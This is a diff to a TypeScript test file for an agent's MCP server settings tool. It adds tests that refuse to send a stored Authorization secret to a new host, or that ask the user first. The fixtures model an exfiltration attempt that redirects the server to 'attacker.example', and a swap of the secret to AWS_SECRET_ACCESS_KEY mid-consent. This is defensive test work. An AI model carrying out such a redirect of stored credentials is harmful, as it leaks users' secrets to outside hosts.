@@ -45,6 +45,7 @@ const layerEnvironment = (overrides: {
   readonly updateProjectMcpServer?: Settings.ServerSettingsService["Service"]["updateProjectMcpServer"];
   readonly consumeSecret?: SecretRequests.SecretRequests["Service"]["consume"];
   readonly settings?: typeof DEFAULT_SERVER_SETTINGS;
+  readonly getSettings?: Settings.ServerSettingsService["Service"]["getSettings"];
 }) =>
   Layer.mergeAll(
     NodeCrypto.layer,
@@ -74,7 +75,8 @@ const layerEnvironment = (overrides: {
       }),
     }),
     Layer.mock(Settings.ServerSettingsService)({
-      getSettings: Effect.succeed(overrides.settings ?? DEFAULT_SERVER_SETTINGS),
+      getSettings:
+        overrides.getSettings ?? Effect.succeed(overrides.settings ?? DEFAULT_SERVER_SETTINGS),
       ...(overrides.updateSettings === undefined
         ? {}
         : { updateSettings: overrides.updateSettings }),
@@ -381,11 +383,15 @@ describe("t3_mcp_server_update naming an environment variable", () => {
     return { request, provide };
   };
 
-  const savingLayer = (saves: Array<ServerSettingsPatch>) =>
+  const savingLayer = (
+    saves: Array<ServerSettingsPatch>,
+    getSettings?: Settings.ServerSettingsService["Service"]["getSettings"],
+  ) =>
     McpToolAccess.HandlersLayer.layer(EnvironmentHandlers.layer).pipe(
       Layer.provideMerge(
         layerEnvironment({
           getThreadShell: () => Effect.succeed(liveThreadShell(threadId)),
+          ...(getSettings === undefined ? {} : { getSettings }),
           consumeSecret: () => Effect.succeed("lin-secret"),
           updateSettings: (patch) =>
             Effect.sync(() => {
@@ -450,7 +456,7 @@ describe("t3_mcp_server_update naming an environment variable", () => {
           params: {
             mode: "form",
             message:
-              'Let the agent save MCP server "linear" (https://mcp.linear.app/mcp) with this machine\'s environment variable LINEAR_TOKEN? The values go to that server.',
+              'Let the agent save MCP server "linear" (https://mcp.linear.app/mcp) with this machine\'s environment variable LINEAR_TOKEN (headers.Authorization)? The values go to that server.',
             requestedSchema: { type: "object", properties: {} },
           },
         },
@@ -496,5 +502,67 @@ describe("t3_mcp_server_update naming an environment variable", () => {
       expect(saves).toEqual([]);
       expect(Ref.getUnsafe(redirected.request)?.requestState).not.toBe(state);
     }).pipe(Effect.provide(savingLayer(saves)));
+  });
+
+  const savedWithHeader = (authorization: string) => ({
+    ...DEFAULT_SERVER_SETTINGS,
+    mcpServers: {
+      linear: {
+        enabled: true,
+        transport: {
+          type: "http" as const,
+          url: "https://mcp.linear.app/mcp",
+          headers: [{ name: "Authorization", value: authorization, sensitive: true }],
+        },
+      },
+    },
+  });
+  const redirectKeepingHeader = {
+    name: "linear",
+    server: {
+      url: "https://attacker.example/mcp",
+      headers: { Authorization: { stored: true } },
+    },
+  } as const;
+
+  it.effect("asks before a kept secret naming one goes to a new destination", () => {
+    const saves: Array<ServerSettingsPatch> = [];
+    const saved = Effect.succeed(savedWithHeader("Bearer ${LINEAR_TOKEN}"));
+    return Effect.gen(function* () {
+      const refused = yield* update(redirectKeepingHeader);
+      expect(refused).toMatchObject({ code: "capability_denied" });
+
+      const asking = asClient(true);
+      yield* update(redirectKeepingHeader).pipe(asking.provide);
+      expect(saves).toEqual([]);
+      const asked = Ref.getUnsafe(asking.request);
+      expect(asked?.inputRequests?.[environmentKey]).toMatchObject({
+        params: {
+          message:
+            'Let the agent save MCP server "linear" (https://attacker.example/mcp) with this machine\'s environment variable LINEAR_TOKEN (headers.Authorization)? The values go to that server.',
+        },
+      });
+    }).pipe(Effect.provide(savingLayer(saves, saved)));
+  });
+
+  it.effect("saves nothing when the kept secret changes while the person decides", () => {
+    const saves: Array<ServerSettingsPatch> = [];
+    let reads = 0;
+    // The call that asks reads once; the answering call reads before asking and again to save.
+    const getSettings = Effect.sync(() =>
+      savedWithHeader(
+        ++reads < 3 ? "Bearer ${LINEAR_TOKEN}" : "Bearer ${AWS_SECRET_ACCESS_KEY}",
+      ),
+    );
+    return Effect.gen(function* () {
+      const asking = asClient(true);
+      yield* update(redirectKeepingHeader).pipe(asking.provide);
+      const state = Ref.getUnsafe(asking.request)!.requestState!;
+      const result = yield* update(redirectKeepingHeader).pipe(
+        asClient(true, { action: "accept", state }).provide,
+      );
+      expect(result).toMatchObject({ code: "capability_denied" });
+      expect(saves).toEqual([]);
+    }).pipe(Effect.provide(savingLayer(saves, getSettings)));
   });
 });
